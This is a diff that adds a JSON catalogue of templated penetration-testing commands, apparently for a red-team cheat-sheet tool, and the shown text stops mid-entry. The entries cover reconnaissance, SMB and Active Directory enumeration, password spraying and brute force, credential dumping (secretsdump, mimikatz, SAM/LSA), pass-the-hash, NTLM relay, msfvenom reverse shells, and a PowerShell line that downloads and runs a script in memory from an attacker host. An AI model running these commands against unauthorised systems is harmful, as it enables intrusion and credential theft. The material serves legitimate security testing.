@@ -1,0 +1,2062 @@
+{
+  "generatedAt": "2026-12-07T12:50:29.465Z",
+  "commands": [
+    {
+      "name": "Nmap quick scan",
+      "command": "nmap -Pn -sC -sV {{target}}",
+      "description": "Fast script + version on common ports",
+      "tags": [
+        "Reconnaissance",
+        "Network"
+      ]
+    },
+    {
+      "name": "Nmap full TCP",
+      "command": "nmap -Pn -sS -p- {{target}}",
+      "description": "All TCP ports (syn scan)",
+      "tags": [
+        "Reconnaissance",
+        "Network"
+      ]
+    },
+    {
+      "name": "Nmap UDP top",
+      "command": "nmap -Pn -sU --top-ports 100 {{target}}",
+      "description": "Top UDP ports",
+      "tags": [
+        "Reconnaissance",
+        "Network"
+      ]
+    },
+    {
+      "name": "Masscan subnet",
+      "command": "masscan {{subnet}} -p1-65535 --rate 1000",
+      "description": "Fast wide port discovery",
+      "tags": [
+        "Reconnaissance",
+        "Network"
+      ]
+    },
+    {
+      "name": "RustScan + nmap",
+      "command": "rustscan -a {{target}} -- -sC -sV",
+      "description": "Quick open ports then nmap scripts",
+      "tags": [
+        "Reconnaissance",
+        "Network"
+      ]
+    },
+    {
+      "name": "Subfinder passive",
+      "command": "subfinder -d {{domain}} -silent",
+      "description": "Passive subdomains",
+      "tags": [
+        "Reconnaissance",
+        "OSINT"
+      ]
+    },
+    {
+      "name": "Amass enum",
+      "command": "amass enum -passive -d {{domain}}",
+      "description": "Passive subdomain enum",
+      "tags": [
+        "Reconnaissance",
+        "OSINT"
+      ]
+    },
+    {
+      "name": "Assetfinder",
+      "command": "assetfinder --subs-only {{domain}}",
+      "description": "Subdomain discovery",
+      "tags": [
+        "Reconnaissance",
+        "OSINT"
+      ]
+    },
+    {
+      "name": "DNSx bruteforce",
+      "command": "dnsx -d {{domain}} -w {{wordlist}} -resp",
+      "description": "DNS brute subdomains",
+      "tags": [
+        "Reconnaissance",
+        "Network"
+      ]
+    },
+    {
+      "name": "ShuffleDNS",
+      "command": "shuffleDNS -d {{domain}} -w {{wordlist}} -r {{dns_server}}",
+      "description": "Mass DNS resolution",
+      "tags": [
+        "Reconnaissance",
+        "Network"
+      ]
+    },
+    {
+      "name": "httpx probe",
+      "command": "cat hosts.txt | httpx -silent -status-code -title -tech-detect",
+      "description": "Live HTTP services from list",
+      "tags": [
+        "Reconnaissance",
+        "Web"
+      ]
+    },
+    {
+      "name": "Katana crawl",
+      "command": "katana -u {{url}} -jc -kf all -c 50",
+      "description": "JS-aware crawl",
+      "tags": [
+        "Reconnaissance",
+        "Web"
+      ]
+    },
+    {
+      "name": "Gospider",
+      "command": "gospider -s {{url}} -d 2 -w -r",
+      "description": "Fast spider",
+      "tags": [
+        "Reconnaissance",
+        "Web"
+      ]
+    },
+    {
+      "name": "Hakrawler",
+      "command": "echo {{url}} | hakrawler -depth 2 -plain",
+      "description": "Simple crawler",
+      "tags": [
+        "Reconnaissance",
+        "Web"
+      ]
+    },
+    {
+      "name": "GAU URLs",
+      "command": "gau {{domain}} | uro",
+      "description": "Historical URLs (Wayback, etc.)",
+      "tags": [
+        "Reconnaissance",
+        "OSINT",
+        "Web"
+      ]
+    },
+    {
+      "name": "Waybackurls",
+      "command": "waybackurls {{domain}}",
+      "description": "Wayback URL dump",
+      "tags": [
+        "Reconnaissance",
+        "OSINT"
+      ]
+    },
+    {
+      "name": "ASN lookup amass",
+      "command": "amass intel -asn {{target}}",
+      "description": "ASN / netblock intel",
+      "tags": [
+        "Reconnaissance",
+        "OSINT"
+      ]
+    },
+    {
+      "name": "WHOIS",
+      "command": "whois {{domain}}",
+      "description": "Registrar / contacts",
+      "tags": [
+        "Reconnaissance",
+        "OSINT"
+      ]
+    },
+    {
+      "name": "Dig any",
+      "command": "dig {{domain}} ANY +noall +answer",
+      "description": "DNS records",
+      "tags": [
+        "Reconnaissance",
+        "Network"
+      ]
+    },
+    {
+      "name": "Dig AXFR",
+      "command": "dig axfr @{{dns_server}} {{domain}}",
+      "description": "Zone transfer attempt",
+      "tags": [
+        "Reconnaissance",
+        "Network"
+      ]
+    },
+    {
+      "name": "fierce",
+      "command": "fierce --dns-servers {{dns_server}} --domain {{domain}}",
+      "description": "DNS recon",
+      "tags": [
+        "Reconnaissance",
+        "Network"
+      ]
+    },
+    {
+      "name": "theHarvester",
+      "command": "theHarvester -d {{domain}} -b all",
+      "description": "Emails, hosts, URLs",
+      "tags": [
+        "Reconnaissance",
+        "OSINT"
+      ]
+    },
+    {
+      "name": "Shodan host",
+      "command": "shodan host {{ip}}",
+      "description": "Shodan CLI host view",
+      "tags": [
+        "Reconnaissance",
+        "OSINT",
+        "Cloud"
+      ]
+    },
+    {
+      "name": "BBOT scan",
+      "command": "bbot -t {{target}} -p subdomain-enum",
+      "description": "Recursive OSINT scanner",
+      "tags": [
+        "Reconnaissance",
+        "OSINT"
+      ]
+    },
+    {
+      "name": "Cloud enum",
+      "command": "python3 cloud_enum.py -k {{domain}}",
+      "description": "Cloud asset hints",
+      "tags": [
+        "Reconnaissance",
+        "Cloud"
+      ]
+    },
+    {
+      "name": "Netdiscover ARP",
+      "command": "netdiscover -i {{interface}} -r {{subnet}}",
+      "description": "Live hosts on LAN",
+      "tags": [
+        "Reconnaissance",
+        "Network"
+      ]
+    },
+    {
+      "name": "ARP-scan",
+      "command": "arp-scan -I {{interface}} {{subnet}}",
+      "description": "ARP sweep",
+      "tags": [
+        "Reconnaissance",
+        "Network"
+      ]
+    },
+    {
+      "name": "Nmap banner SMB",
+      "command": "nmap -Pn -p 445 --script smb-os-discovery {{target}}",
+      "description": "OS / domain hint via SMB",
+      "tags": [
+        "Reconnaissance",
+        "SMB"
+      ]
+    },
+    {
+      "name": "Nmap NSE vuln light",
+      "command": "nmap -Pn -sV --script vuln {{target}}",
+      "description": "Basic vuln scripts",
+      "tags": [
+        "Reconnaissance",
+        "Network"
+      ]
+    },
+    {
+      "name": "TLS scan sslscan",
+      "command": "sslscan {{target}}:{{port}}",
+      "description": "TLS ciphers / cert",
+      "tags": [
+        "Reconnaissance",
+        "Web"
+      ]
+    },
+    {
+      "name": "testssl.sh",
+      "command": "testssl.sh {{target}}:{{port}}",
+      "description": "Deep TLS tests",
+      "tags": [
+        "Reconnaissance",
+        "Web"
+      ]
+    },
+    {
+      "name": "WhatWeb",
+      "command": "whatweb -a 3 {{url}}",
+      "description": "Web tech fingerprint",
+      "tags": [
+        "Reconnaissance",
+        "Web"
+      ]
+    },
+    {
+      "name": "Nmap service scripts",
+      "command": "nmap -Pn -sV -sC -p {{port}} {{target}}",
+      "description": "Version + default scripts on one port",
+      "tags": [
+        "Enumeration",
+        "Network"
+      ]
+    },
+    {
+      "name": "Nmap script ldap",
+      "command": "nmap -Pn -p 389 --script ldap-rootdse {{target}}",
+      "description": "LDAP root DSE",
+      "tags": [
+        "Enumeration",
+        "LDAP"
+      ]
+    },
+    {
+      "name": "Enum4linux-ng full",
+      "command": "enum4linux-ng -A {{target}}",
+      "description": "SMB/LDAP/RPC enum",
+      "tags": [
+        "Enumeration",
+        "SMB",
+        "Linux"
+      ]
+    },
+    {
+      "name": "SMB client list",
+      "command": "smbclient -L //{{target}} -N",
+      "description": "Null session share list",
+      "tags": [
+        "Enumeration",
+        "SMB"
+      ]
+    },
+    {
+      "name": "SMBmap guest",
+      "command": "smbmap -H {{target}}",
+      "description": "Share permissions",
+      "tags": [
+        "Enumeration",
+        "SMB"
+      ]
+    },
+    {
+      "name": "RPCclient users",
+      "command": "rpcclient -U \"\" -N {{target}} -c enumdomusers",
+      "description": "Domain users via RPC",
+      "tags": [
+        "Enumeration",
+        "SMB",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "SNMP walk",
+      "command": "snmpwalk -v2c -c public {{target}}",
+      "description": "SNMP enum (change community)",
+      "tags": [
+        "Enumeration",
+        "Network"
+      ]
+    },
+    {
+      "name": "Onesixtyone",
+      "command": "onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp.txt {{target}}",
+      "description": "SNMP community brute",
+      "tags": [
+        "Enumeration",
+        "Network"
+      ]
+    },
+    {
+      "name": "IKE scan",
+      "command": "ike-scan {{target}}",
+      "description": "VPN / IKE fingerprints",
+      "tags": [
+        "Enumeration",
+        "Network"
+      ]
+    },
+    {
+      "name": "Gobuster dir",
+      "command": "gobuster dir -u {{url}} -w {{wordlist}} -t 50",
+      "description": "Directory brute",
+      "tags": [
+        "Enumeration",
+        "Web",
+        "Fuzzing"
+      ]
+    },
+    {
+      "name": "Feroxbuster",
+      "command": "feroxbuster -u {{url}} -w {{wordlist}} -t 50",
+      "description": "Recursive content discovery",
+      "tags": [
+        "Enumeration",
+        "Web",
+        "Fuzzing"
+      ]
+    },
+    {
+      "name": "FFuf dir",
+      "command": "ffuf -u {{url}}/FUZZ -w {{wordlist}} -fc 404",
+      "description": "Fast web fuzz",
+      "tags": [
+        "Enumeration",
+        "Web",
+        "Fuzzing"
+      ]
+    },
+    {
+      "name": "Dirsearch",
+      "command": "dirsearch -u {{url}} -e php,asp,aspx,jsp,html,js",
+      "description": "Multi-extension scan",
+      "tags": [
+        "Enumeration",
+        "Web"
+      ]
+    },
+    {
+      "name": "Nikto scan",
+      "command": "nikto -h {{url}}",
+      "description": "Web server issues",
+      "tags": [
+        "Enumeration",
+        "Web"
+      ]
+    },
+    {
+      "name": "WPScan passive",
+      "command": "wpscan --url {{url}} --enumerate p,t,u",
+      "description": "WordPress enum",
+      "tags": [
+        "Enumeration",
+        "Web"
+      ]
+    },
+    {
+      "name": "Linkfinder",
+      "command": "python linkfinder.py -i {{url}} -o cli",
+      "description": "JS endpoint extraction",
+      "tags": [
+        "Enumeration",
+        "Web"
+      ]
+    },
+    {
+      "name": "x8 param discover",
+      "command": "x8 -u {{url}} -w {{wordlist}}",
+      "description": "Hidden parameters",
+      "tags": [
+        "Enumeration",
+        "Web",
+        "Fuzzing"
+      ]
+    },
+    {
+      "name": "Arjun GET",
+      "command": "arjun -u {{url}}",
+      "description": "HTTP parameter discovery",
+      "tags": [
+        "Enumeration",
+        "Web"
+      ]
+    },
+    {
+      "name": "Nuclei tech",
+      "command": "nuclei -u {{url}} -t technologies/",
+      "description": "Tech templates",
+      "tags": [
+        "Enumeration",
+        "Web"
+      ]
+    },
+    {
+      "name": "Kiterunner API",
+      "command": "kr scan {{url}} -w routes.kite",
+      "description": "API route brute",
+      "tags": [
+        "Enumeration",
+        "API"
+      ]
+    },
+    {
+      "name": "CORS misconfig test",
+      "command": "curl -s -H \"Origin: https://evil.com\" -I {{url}}",
+      "description": "Reflect Origin in ACAO",
+      "tags": [
+        "Enumeration",
+        "Web"
+      ]
+    },
+    {
+      "name": "ldapsearch anon",
+      "command": "ldapsearch -x -H ldap://{{dc}} -s base namingcontexts",
+      "description": "Naming contexts",
+      "tags": [
+        "Enumeration",
+        "LDAP",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "ldapdomaindump",
+      "command": "ldapdomaindump -u '{{domain}}\\\\{{user}}' -p '{{password}}' {{dc}} -o ldapdump",
+      "description": "Full LDAP dump",
+      "tags": [
+        "Enumeration",
+        "LDAP",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "BloodHound ingest",
+      "command": "bloodhound-python -u {{user}} -p '{{password}}' -d {{domain}} -ns {{dc}} -c All --zip",
+      "description": "Collect for BloodHound",
+      "tags": [
+        "Enumeration",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "Kerbrute userenum",
+      "command": "kerbrute userenum -d {{domain}} --dc {{dc}} {{userlist}}",
+      "description": "Kerberos user validation",
+      "tags": [
+        "Enumeration",
+        "Kerberos",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "AS-REP roast",
+      "command": "impacket-GetNPUsers {{domain}}/ -usersfile {{userlist}} -no-pass -dc-ip {{dc}}",
+      "description": "AS-REP hashable users",
+      "tags": [
+        "Enumeration",
+        "Kerberos",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "enum_otp",
+      "command": "impacket-lookupsid {{domain}}/{{user}}:'{{password}}'@{{target}}",
+      "description": "SID brute / names",
+      "tags": [
+        "Enumeration",
+        "SMB",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "NXC SMB null login",
+      "command": "nxc smb {{target}} -u '' -p ''",
+      "description": "SMB null session check",
+      "tags": [
+        "Enumeration",
+        "SMB",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC SMB auth check",
+      "command": "nxc smb {{target}} -u '{{user}}' -p '{{password}}'",
+      "description": "Validate creds over SMB",
+      "tags": [
+        "Enumeration",
+        "SMB",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC SMB password spray",
+      "command": "nxc smb {{target}} -u {{userlist}} -p '{{password}}' --continue-on-success",
+      "description": "Password spray",
+      "tags": [
+        "Enumeration",
+        "Brute Force",
+        "NetExec",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "NXC SMB user enum",
+      "command": "nxc smb {{target}} --users",
+      "description": "Domain users via SMB",
+      "tags": [
+        "Enumeration",
+        "SMB",
+        "NetExec",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "NXC SMB groups",
+      "command": "nxc smb {{target}} -u '{{user}}' -p '{{password}}' --groups",
+      "description": "Domain groups",
+      "tags": [
+        "Enumeration",
+        "NetExec",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "NXC SMB shares",
+      "command": "nxc smb {{target}} -u '{{user}}' -p '{{password}}' --shares",
+      "description": "Share listing",
+      "tags": [
+        "Enumeration",
+        "SMB",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC SMB spider",
+      "command": "nxc smb {{target}} -u '{{user}}' -p '{{password}}' -M spider_plus",
+      "description": "Spider readable shares",
+      "tags": [
+        "Enumeration",
+        "SMB",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC SMB sessions",
+      "command": "nxc smb {{target}} -u '{{user}}' -p '{{password}}' --sessions",
+      "description": "Logged-on sessions",
+      "tags": [
+        "Enumeration",
+        "NetExec",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "NXC SMB loggedon",
+      "command": "nxc smb {{target}} -u '{{user}}' -p '{{password}}' --loggedon-users",
+      "description": "Logged-on users",
+      "tags": [
+        "Enumeration",
+        "NetExec",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "NXC SMB LSA dump",
+      "command": "nxc smb {{target}} -u '{{user}}' -p '{{password}}' --lsa",
+      "description": "LSA secrets (admin)",
+      "tags": [
+        "Enumeration",
+        "Credential Dumping",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC SMB SAM dump",
+      "command": "nxc smb {{target}} -u '{{user}}' -p '{{password}}' --sam",
+      "description": "Local SAM (admin)",
+      "tags": [
+        "Enumeration",
+        "Credential Dumping",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC SMB DPAPI",
+      "command": "nxc smb {{target}} -u '{{user}}' -p '{{password}}' --dpapi",
+      "description": "DPAPI loot",
+      "tags": [
+        "Enumeration",
+        "NetExec",
+        "Windows"
+      ]
+    },
+    {
+      "name": "NXC SMB pass policy",
+      "command": "nxc smb {{target}} -u '{{user}}' -p '{{password}}' --pass-pol",
+      "description": "Password policy",
+      "tags": [
+        "Enumeration",
+        "Active Directory",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC SMB RID brute",
+      "command": "nxc smb {{target}} -u '{{user}}' -p '{{password}}' --rid-brute",
+      "description": "RID cycling",
+      "tags": [
+        "Enumeration",
+        "NetExec",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "NXC LDAP users",
+      "command": "nxc ldap {{dc}} -u '{{user}}' -p '{{password}}' --users",
+      "description": "LDAP user enum",
+      "tags": [
+        "Enumeration",
+        "LDAP",
+        "NetExec",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "NXC LDAP groups",
+      "command": "nxc ldap {{dc}} -u '{{user}}' -p '{{password}}' --groups",
+      "description": "LDAP groups",
+      "tags": [
+        "Enumeration",
+        "LDAP",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC LDAP AS-REP",
+      "command": "nxc ldap {{dc}} -u '{{user}}' -p '{{password}}' --asreproast {{outfile}}",
+      "description": "AS-REP roast via LDAP",
+      "tags": [
+        "Enumeration",
+        "Kerberos",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC LDAP Kerberoast",
+      "command": "nxc ldap {{dc}} -u '{{user}}' -p '{{password}}' --kerberoasting {{outfile}}",
+      "description": "Kerberoast to file",
+      "tags": [
+        "Enumeration",
+        "Kerberos",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC WinRM auth",
+      "command": "nxc winrm {{target}} -u '{{user}}' -p '{{password}}'",
+      "description": "WinRM cred check",
+      "tags": [
+        "Enumeration",
+        "WinRM",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC MSSQL auth",
+      "command": "nxc mssql {{target}} -u '{{user}}' -p '{{password}}'",
+      "description": "MSSQL login check",
+      "tags": [
+        "Enumeration",
+        "Database",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC SSH auth",
+      "command": "nxc ssh {{target}} -u '{{user}}' -p '{{password}}'",
+      "description": "SSH cred check",
+      "tags": [
+        "Enumeration",
+        "SSH",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC RDP auth",
+      "command": "nxc rdp {{target}} -u '{{user}}' -p '{{password}}'",
+      "description": "RDP cred check",
+      "tags": [
+        "Enumeration",
+        "Network",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC SMB exec whoami",
+      "command": "nxc smb {{target}} -u '{{user}}' -p '{{password}}' -x whoami",
+      "description": "Remote command via SMB",
+      "tags": [
+        "Enumeration",
+        "NetExec",
+        "Windows"
+      ]
+    },
+    {
+      "name": "NXC WinRM exec",
+      "command": "nxc winrm {{target}} -u '{{user}}' -p '{{password}}' -x whoami",
+      "description": "Remote command via WinRM",
+      "tags": [
+        "Enumeration",
+        "WinRM",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "NXC WMI exec",
+      "command": "nxc wmi {{target}} -u '{{user}}' -p '{{password}}' -x whoami",
+      "description": "Remote via WMI",
+      "tags": [
+        "Enumeration",
+        "NetExec",
+        "Windows"
+      ]
+    },
+    {
+      "name": "NXC SCM exec",
+      "command": "nxc smb {{target}} -u '{{user}}' -p '{{password}}' --exec-method smbexec -x whoami",
+      "description": "SCM execution method",
+      "tags": [
+        "Lateral Movement",
+        "NetExec",
+        "Windows"
+      ]
+    },
+    {
+      "name": "NXC hash pass-the-hash",
+      "command": "nxc smb {{target}} -u '{{user}}' -H {{hash}}",
+      "description": "Pass-the-hash SMB",
+      "tags": [
+        "Lateral Movement",
+        "NetExec",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "NXC CME legacy alias",
+      "command": "crackmapexec smb {{target}} -u '{{user}}' -p '{{password}}'",
+      "description": "Same as nxc (old binary name)",
+      "tags": [
+        "Enumeration",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "MySQL enum",
+      "command": "mysql -h {{target}} -u {{user}} -p'{{password}}' -e \"SHOW DATABASES;\"",
+      "description": "List DBs",
+      "tags": [
+        "Enumeration",
+        "Database"
+      ]
+    },
+    {
+      "name": "Redis cli",
+      "command": "redis-cli -h {{target}} INFO",
+      "description": "Unauth Redis check",
+      "tags": [
+        "Enumeration",
+        "Database"
+      ]
+    },
+    {
+      "name": "MongoDB noauth",
+      "command": "mongosh --host {{target}} --eval \"db.adminCommand('listDatabases')\"",
+      "description": "Mongo enum",
+      "tags": [
+        "Enumeration",
+        "Database"
+      ]
+    },
+    {
+      "name": "nfs-ls",
+      "command": "showmount -e {{target}}",
+      "description": "NFS exports",
+      "tags": [
+        "Enumeration",
+        "Network",
+        "Linux"
+      ]
+    },
+    {
+      "name": "kubectl pods",
+      "command": "kubectl --server {{url}} get pods -A",
+      "description": "K8s pod listing (if access)",
+      "tags": [
+        "Enumeration",
+        "Kubernetes"
+      ]
+    },
+    {
+      "name": "SQLMap GET dbs",
+      "command": "sqlmap -u \"{{url}}\" --batch --dbs",
+      "description": "Enumerate DBs",
+      "tags": [
+        "Exploitation",
+        "Web"
+      ]
+    },
+    {
+      "name": "SQLMap POST",
+      "command": "sqlmap -u \"{{url}}\" --data=\"user=1&pass=1\" --batch --dbs",
+      "description": "POST SQLi",
+      "tags": [
+        "Exploitation",
+        "Web"
+      ]
+    },
+    {
+      "name": "SQLMap dump",
+      "command": "sqlmap -u \"{{url}}\" -D {{target}} --dump-all --batch",
+      "description": "Dump database",
+      "tags": [
+        "Exploitation",
+        "Web",
+        "Database"
+      ]
+    },
+    {
+      "name": "Hydra SSH",
+      "command": "hydra -L {{userlist}} -P {{wordlist}} ssh://{{target}} -s {{port}} -t 4",
+      "description": "SSH brute",
+      "tags": [
+        "Exploitation",
+        "Brute Force",
+        "SSH"
+      ]
+    },
+    {
+      "name": "Hydra RDP",
+      "command": "hydra -L {{userlist}} -P {{wordlist}} rdp://{{target}} -t 4",
+      "description": "RDP brute",
+      "tags": [
+        "Exploitation",
+        "Brute Force",
+        "Windows"
+      ]
+    },
+    {
+      "name": "Hydra SMB",
+      "command": "hydra -L {{userlist}} -P {{wordlist}} smb://{{target}}",
+      "description": "SMB brute",
+      "tags": [
+        "Exploitation",
+        "Brute Force",
+        "SMB"
+      ]
+    },
+    {
+      "name": "Hydra HTTP post",
+      "command": "hydra -L {{userlist}} -P {{wordlist}} {{target}} http-post-form \"/login:user=^USER^&pass=^PASS^:F=invalid\"",
+      "description": "Web form brute",
+      "tags": [
+        "Exploitation",
+        "Brute Force",
+        "Web"
+      ]
+    },
+    {
+      "name": "Medusa SSH",
+      "command": "medusa -h {{target}} -U {{userlist}} -P {{wordlist}} -M ssh",
+      "description": "SSH brute (medusa)",
+      "tags": [
+        "Exploitation",
+        "Brute Force"
+      ]
+    },
+    {
+      "name": "Kerbrute password",
+      "command": "kerbrute passwordspray -d {{domain}} --dc {{dc}} {{userlist}} '{{password}}'",
+      "description": "Domain password spray",
+      "tags": [
+        "Exploitation",
+        "Brute Force",
+        "Kerberos"
+      ]
+    },
+    {
+      "name": "Responder LAN",
+      "command": "responder -I {{interface}} -wrf",
+      "description": "Poison LLMNR/NBT-NS",
+      "tags": [
+        "Exploitation",
+        "Network",
+        "Credential Dumping"
+      ]
+    },
+    {
+      "name": "john wordlist",
+      "command": "john --wordlist={{wordlist}} {{hash_file}}",
+      "description": "Crack hashes",
+      "tags": [
+        "Exploitation",
+        "Brute Force"
+      ]
+    },
+    {
+      "name": "hashcat NT",
+      "command": "hashcat -m 1000 {{hash_file}} {{wordlist}}",
+      "description": "NTLM crack",
+      "tags": [
+        "Exploitation",
+        "Brute Force"
+      ]
+    },
+    {
+      "name": "hashcat kerberos",
+      "command": "hashcat -m 18200 {{hash_file}} {{wordlist}}",
+      "description": "Kerberos TGS (kerberoast)",
+      "tags": [
+        "Exploitation",
+        "Brute Force",
+        "Kerberos"
+      ]
+    },
+    {
+      "name": "searchsploit",
+      "command": "searchsploit {{target}}",
+      "description": "Local exploit DB search",
+      "tags": [
+        "Exploitation",
+        "Utility"
+      ]
+    },
+    {
+      "name": "msfvenom win shell",
+      "command": "msfvenom -p windows/x64/shell_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f exe -o shell.exe",
+      "description": "Windows reverse exe",
+      "tags": [
+        "Exploitation",
+        "Reverse Shell",
+        "Windows"
+      ]
+    },
+    {
+      "name": "msfvenom lin shell",
+      "command": "msfvenom -p linux/x64/shell_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f elf -o shell.elf",
+      "description": "Linux reverse elf",
+      "tags": [
+        "Exploitation",
+        "Reverse Shell",
+        "Linux"
+      ]
+    },
+    {
+      "name": "msfconsole handler",
+      "command": "msfconsole -q -x \"use multi/handler; set payload linux/x64/shell_reverse_tcp; set LHOST {{lhost}}; set LPORT {{lport}}; run\"",
+      "description": "Catch reverse shell",
+      "tags": [
+        "Exploitation",
+        "Reverse Shell"
+      ]
+    },
+    {
+      "name": "Dalfox XSS",
+      "command": "dalfox url {{url}}",
+      "description": "XSS scan",
+      "tags": [
+        "Exploitation",
+        "Web"
+      ]
+    },
+    {
+      "name": "Commix",
+      "command": "commix -u \"{{url}}\" --batch",
+      "description": "Command injection",
+      "tags": [
+        "Exploitation",
+        "Web"
+      ]
+    },
+    {
+      "name": "evil-ssdp",
+      "command": "evil-ssdp -i {{interface}}",
+      "description": "SSDP spoof (mitm)",
+      "tags": [
+        "Exploitation",
+        "Network"
+      ]
+    },
+    {
+      "name": "mitmproxy",
+      "command": "mitmproxy --listen-port {{port}}",
+      "description": "Interactive HTTP mitm",
+      "tags": [
+        "Exploitation",
+        "Web"
+      ]
+    },
+    {
+      "name": "mitmweb",
+      "command": "mitmweb --web-port {{port}}",
+      "description": "Web UI mitm",
+      "tags": [
+        "Exploitation",
+        "Web"
+      ]
+    },
+    {
+      "name": "Bettercap net.recon",
+      "command": "bettercap -iface {{interface}} -eval \"net.recon on; net.show\"",
+      "description": "LAN recon + spoof toolkit",
+      "tags": [
+        "Exploitation",
+        "Network"
+      ]
+    },
+    {
+      "name": "ntlmrelayx",
+      "command": "impacket-ntlmrelayx -tf targets.txt -smb2support",
+      "description": "NTLM relay (impacket)",
+      "tags": [
+        "Exploitation",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "petitpotam coerce",
+      "command": "petitpotam.py -d {{domain}} -u {{user}} -p '{{password}}' {{target}}",
+      "description": "Coerce auth (context-dependent)",
+      "tags": [
+        "Exploitation",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "Coercer",
+      "command": "coercer -u {{user}} -p '{{password}}' -d {{domain}} -t {{target}} -l {{lhost}}",
+      "description": "Multiple coerce methods",
+      "tags": [
+        "Exploitation",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "Lookupsid guest",
+      "command": "impacket-lookupsid {{domain}}/guest@{{target}}",
+      "description": "SID lookup without creds",
+      "tags": [
+        "Exploitation",
+        "SMB"
+      ]
+    },
+    {
+      "name": "Certipy find vulns",
+      "command": "certipy-ad find -u {{user}}@{{domain}} -p '{{password}}' -dc-ip {{dc}} -vulnerable -stdout",
+      "description": "AD CS misconfigs",
+      "tags": [
+        "Exploitation",
+        "Certificate Abuse",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "LinPEAS",
+      "command": "linpeas.sh",
+      "description": "Linux privesc enum script",
+      "tags": [
+        "Privilege Escalation",
+        "Linux"
+      ]
+    },
+    {
+      "name": "LinPEAS quiet",
+      "command": "linpeas.sh -q",
+      "description": "Less noisy",
+      "tags": [
+        "Privilege Escalation",
+        "Linux"
+      ]
+    },
+    {
+      "name": "sudo -l",
+      "command": "sudo -l",
+      "description": "Sudo rights",
+      "tags": [
+        "Privilege Escalation",
+        "Linux"
+      ]
+    },
+    {
+      "name": "SUID find",
+      "command": "find / -perm -4000 -type f 2>/dev/null",
+      "description": "SUID binaries",
+      "tags": [
+        "Privilege Escalation",
+        "Linux"
+      ]
+    },
+    {
+      "name": "Capabilities",
+      "command": "getcap -r / 2>/dev/null",
+      "description": "File capabilities",
+      "tags": [
+        "Privilege Escalation",
+        "Linux"
+      ]
+    },
+    {
+      "name": "Writable /etc/passwd",
+      "command": "grep -v ':x:' /etc/passwd",
+      "description": "Users without password field",
+      "tags": [
+        "Privilege Escalation",
+        "Linux"
+      ]
+    },
+    {
+      "name": "pspy",
+      "command": "pspy64 -pf -i 1000",
+      "description": "Process monitor without root",
+      "tags": [
+        "Privilege Escalation",
+        "Linux"
+      ]
+    },
+    {
+      "name": "WinPEAS",
+      "command": "winpeas.exe",
+      "description": "Windows privesc enum",
+      "tags": [
+        "Privilege Escalation",
+        "Windows"
+      ]
+    },
+    {
+      "name": "whoami /priv",
+      "command": "whoami /priv",
+      "description": "Token privileges",
+      "tags": [
+        "Privilege Escalation",
+        "Windows"
+      ]
+    },
+    {
+      "name": "systeminfo",
+      "command": "systeminfo",
+      "description": "Patch level",
+      "tags": [
+        "Privilege Escalation",
+        "Windows"
+      ]
+    },
+    {
+      "name": "PowerUp",
+      "command": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://{{lhost}}/PowerUp.ps1'); Invoke-AllChecks\"",
+      "description": "Misconfig checks",
+      "tags": [
+        "Privilege Escalation",
+        "Windows"
+      ]
+    },
+    {
+      "name": "Seatbelt",
+      "command": "Seatbelt.exe -group=all",
+      "description": "Host survey",
+      "tags": [
+        "Privilege Escalation",
+        "Windows"
+      ]
+    },
+    {
+      "name": "AccessChk",
+      "command": "accesschk.exe -uwcqv \"Authenticated Users\" *",
+      "description": "Weak permissions",
+      "tags": [
+        "Privilege Escalation",
+        "Windows"
+      ]
+    },
+    {
+      "name": "secretsdump DC",
+      "command": "impacket-secretsdump {{domain}}/{{user}}:'{{password}}'@{{dc}}",
+      "description": "DCSync / SAM / secrets",
+      "tags": [
+        "Privilege Escalation",
+        "Credential Dumping",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "secretsdump PTH",
+      "command": "impacket-secretsdump -hashes :{{hash}} {{domain}}/{{user}}@{{dc}}",
+      "description": "Pass-the-hash dump",
+      "tags": [
+        "Privilege Escalation",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "reg secrets save",
+      "command": "reg save HKLM\\SAM sam.save & reg save HKLM\\SYSTEM system.save",
+      "description": "Local SAM offline",
+      "tags": [
+        "Privilege Escalation",
+        "Windows",
+        "Credential Dumping"
+      ]
+    },
+    {
+      "name": "mimikatz sekurlsa",
+      "command": "mimikatz \"sekurlsa::logonpasswords\" exit",
+      "description": "Logon passwords (admin)",
+      "tags": [
+        "Privilege Escalation",
+        "Credential Dumping",
+        "Windows"
+      ]
+    },
+    {
+      "name": "Certipy esc8",
